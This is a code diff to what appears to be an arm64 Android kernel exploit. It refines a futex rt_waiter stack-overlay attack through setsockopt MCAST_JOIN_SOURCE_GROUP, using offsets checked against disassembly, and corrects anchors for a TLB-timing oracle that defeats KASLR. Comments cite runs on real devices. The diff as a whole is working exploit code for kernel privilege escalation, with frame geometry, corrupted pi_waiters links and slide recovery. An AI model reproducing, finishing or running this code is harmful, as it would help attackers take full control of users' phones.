@@ -7,33 +7,42 @@
 #define MCAST_JOIN_SOURCE_GROUP 46
 #endif
 
-#define SLIDE_MAX_ATTEMPTS 20
+/* One fire per boot: the walk's re-enqueue re-links the waiter into the
+ * real task's pi_waiters with the planted links, so every later fire
+ * walks a corrupted tree (see docs/OPEN_PROBLEM.md). */
+#define SLIDE_MAX_ATTEMPTS 1
 #define SLIDE_CONSUME_DELAY 2000
 #define SLIDE_CONSUME_USEC 0
 
 /* ---------------- setsockopt-MCAST stamp overlay (z3q stack geometry) ----
  * The waiter (do_futex inlined rt_waiter) sits at SP0-0x190. The
  * IPPROTO_IP MCAST_JOIN_SOURCE_GROUP path copies a 264-byte
- * struct group_source_req to do_ip_setsockopt's frame at sp+0x20 with the
- * chain depth SP0-0x250 (sys_setsockopt 0x50 + springboard 0x10 +
- * sock_common_setsockopt 0x10 + springboard 0x10 + udp_setsockopt 0x10 +
- * ip_setsockopt 0x30 + do_ip_setsockopt 0x190), so the gsr lands at
- * SP0-0x230 and the waiter's fields are gsr+0xa0..0xe8 — ALL inside the
- * fully-controlled copy (the family/port validation happens AFTER the
- * copy and its EINVAL return is irrelevant to the stamp).
+ * struct group_source_req to do_ip_setsockopt's frame at sp+0x20, so the
+ * gsr lands 0x80 below the waiter: waiter field F is at gsr+0x80+F.
  *
- * All frame sizes and both copy sites are disasm-verified against the
- * shipped vmlinux (out/vmlinux): __arm64_sys_futex 0x70 + do_futex 0x1e0
- * with the inlined rt_waiter at sp+0xc0 ("add x28, sp, #0xc0"); the gsr
- * copy is "add x0, sp, #0x20; mov w2, #0x108; bl __arch_copy_from_user"
- * in do_ip_setsockopt. waiter - gsr = (SP0-0x190) - (SP0-0x230) = 0xa0
- * (the old 0x40 table planted 0x60 above the waiter and never stamped
- * it).
+ *   waiter: __arm64_sys_futex      0x70
+ *           do_futex               0x1e0   rt_waiter at +0xc0
+ *           -> SP0-0x70-0x1e0+0xc0 = SP0-0x190
+ *   stamp:  __arm64_sys_setsockopt 0x50
+ *           sock_common_setsockopt 0x10
+ *           udp_setsockopt         0x10
+ *           ip_setsockopt          0x30
+ *           do_ip_setsockopt       0x190  gsr copy at +0x20
+ *           -> SP0-0x230+0x20      = SP0-0x210
  *
- * The pselect overlay cannot work on this build: its fd_set buffers span
- * [SP0-0x210, SP0-0x138) but only the first 15 qwords are user-controlled,
- * ending 8 bytes ABOVE the waiter's tree_entry. */
-#define STAMP_GSR_WAITER_OFF 0xa0
+ * The two jopp_springboard_blr_x8 hops add NOTHING: each is
+ * `stp x16,xzr,[sp,#-0x10]!` ... `ldp x16,xzr,[sp],#0x10` ... `br x8`,
+ * so it pops its frame before the tail branch and the callee enters at the
+ * caller's sp (raw encodings a9bf7ff0 / a8c17ff0 / d61f0100). Counting
+ * them as 0x10 each gives the wrong 0x250 chain and 0xa0 delta, which
+ * plants the tree_entry 0x20 above the waiter and never erases it — every
+ * fire then walked stale fields (all the 2026-11-05 run logs end at the
+ * sched_setattr with no post-fire line).
+ *
+ * The family/port validation happens AFTER the copy, so its EINVAL return
+ * is irrelevant to the stamp. The pselect overlay cannot work on this
+ * build (its fd_set window ends above tree_entry). */
+#define STAMP_GSR_WAITER_OFF 0x80
 #define STAMP_BUF_SZ 264
 #define STAMP_ROUNDS 200000
 
@@ -96,7 +105,7 @@ static uint64_t slide_slide;   /* per-boot KASLR slide (prefetch oracle) */
  * vmalloc window instead of the image base. First-touch timing cannot
  * false-ACCEPT (a walk costs >= 14 ticks); it can only false-reject
  * (interrupt hiccup), which the outer per-core/per-round retries absorb.
- * The three anchor grids (+0x2000 / +0x1980000 / +0x2c07000 at 2MB
+ * The three anchor grids (+0x2000 / +0x1980000 / +0x2b87000 at 2MB
  * steps) are mutually disjoint (their pairwise deltas are not 2MB
  * multiples), so a single scan touches each page exactly once and never
  * warms another hypothesis's anchor. */
@@ -163,8 +172,9 @@ static void slide_wake_big_clusters(void)
  * executes anything, that page is TLB-resident. The scan does its own
  * syscalls (getpid) before and during the sweep to keep the vectors page
  * AND the sys_call_table page (image_base+0x1980000, read by every
- * syscall) AND the jiffies page (image_base+0x2c07000 — the TRUE jiffies
- * link VA is 0xffffff800ac07180; the old 0x2b87000 anchor probed a page
+ * syscall) AND the jiffies page (image_base+0x2b87000: nm gives jiffies =
+ * 0xffffff8008287180, i.e. link+0x2b87180; the 0x2c07000 value in the
+ * previous commit was a typo that probed keyring .data instead, and the
  * 0x80180 away whose hotness tracked system activity, not the tick —
  * the oracle "succeeded" on busy boots and went blind on idle ones
  * without ever validating jiffies). A pinned, running core takes its
@@ -172,7 +182,7 @@ static void slide_wake_big_clusters(void)
  * syscall) hot on the probing core — an idle phone suspend-cycles and
  * flushes the TLB, so a silent sweep measures nothing (run 13).
  *
- * The rule: the LOWEST 2MB slot whose +0x2000, +0x1980000 and +0x2c07000
+ * The rule: the LOWEST 2MB slot whose +0x2000, +0x1980000 and +0x2b87000
  * pages all pass a FIRST-TOUCH timing (< 10 ticks, no retry — see
  * slide_prefetch_first) is the image base: only the TRUE hypothesis's
  * trio is naturally TLB-hot on a syscall-issuing, tick-taking core
@@ -192,26 +202,31 @@ static uint64_t slide_scan_image_base(void)
     for (int i = 0; i < 32; i++) {
         (void)getpid();
     }
-    uint64_t probed = 0;
+    uint64_t probed = 0, first = ~0ULL;
+    int candidates = 0;
     for (uint64_t va = link; va < limit; va += 0x200000ULL) {
         if ((++probed & 0x3f) == 0) {
             (void)getpid();
         }
         uint64_t tv = slide_prefetch_first(va + 0x2000ULL);
         if (tv < 10) {
+            /* a syscall reads the TRUE hypothesis's sys_call_table page, so
+             * this getpid() warms exactly the page the anchor should see hot */
+            (void)getpid();
             uint64_t ts = slide_prefetch_first(va + 0x1980000ULL);
-            uint64_t tj = slide_prefetch_first(va + 0x2c07000ULL);
+            uint64_t tj = slide_prefetch_first(va + 0x2b87000ULL);
             if (ts < 10 && tj < 10) {
-                pr_info("slide oracle trio va=%016llx t_vec=%llu t_sct=%llu "
-                        "t_jif=%llu\n",
-                        (unsigned long long)va,
-                        (unsigned long long)tv, (unsigned long long)ts,
-                        (unsigned long long)tj);
-                return va;
+                pr_success("slide oracle trio va=%016llx\n",
+                           (unsigned long long)va);
+                if (candidates == 0)
+                    first = va;
+                candidates++;
             }
         }
     }
-    return ~0ULL;
+    pr_info("slide oracle scan done candidates=%d first=%016llx\n",
+            candidates, (unsigned long long)first);
+    return first;
 }
 
 static uint64_t slide_oracle_find_slide(void)
@@ -252,9 +267,26 @@ static uint64_t slide_oracle_find_slide(void)
                 pr_info("slide oracle: core %d offline\n", core);
                 continue;
             }
+            /* The single-scan answer is not stable (2026-11-06 device
+             * session: the same boot returned 0x200000 and 0x400000 on
+             * consecutive runs), so require three consecutive scans to
+             * agree before a hypothesis is accepted. */
             uint64_t base = slide_scan_image_base();
+            if (base != ~0ULL) {
+                for (int v = 0; v < 2; v++) {
+                    uint64_t again = slide_scan_image_base();
+                    if (again != base) {
+                        pr_info("slide oracle: unstable %016llx vs %016llx\n",
+                                (unsigned long long)base,
+                                (unsigned long long)again);
+                        base = ~0ULL;
+                        break;
+                    }
+                }
+            }
             if (base == ~0ULL) {
-                pr_info("slide oracle: core %d sees no image cluster\n", core);
+                pr_info("slide oracle: core %d sees no stable image base\n",
+                        core);
                 continue;
             }
             uint64_t slide = base - KIMAGE_TEXT_BASE;
@@ -813,6 +845,12 @@ int slide_leak_kernel_base(void) {
   pr_success("slide oracle set kaslr_base=%016llx slide=%016llx\n",
              (unsigned long long)kaslr_base,
              (unsigned long long)kaslr_slide);
+  if (getenv("GHOSTLOCK_ORACLE_ONLY")) {
+    /* zero-risk mode: report the oracle result and stop before the race */
+    pr_success("slide oracle-only done slide=%016llx\n",
+               (unsigned long long)slide_slide);
+    return 0;
+  }
 #ifdef CFGOPS_4_19_STYLE
   pr_warning("slide: bootid rb-gadget values derived for 4.19 "
              "(READ_PAIR=%016llx RANDOM_BOOT_ID_DATA=%016llx)\n",
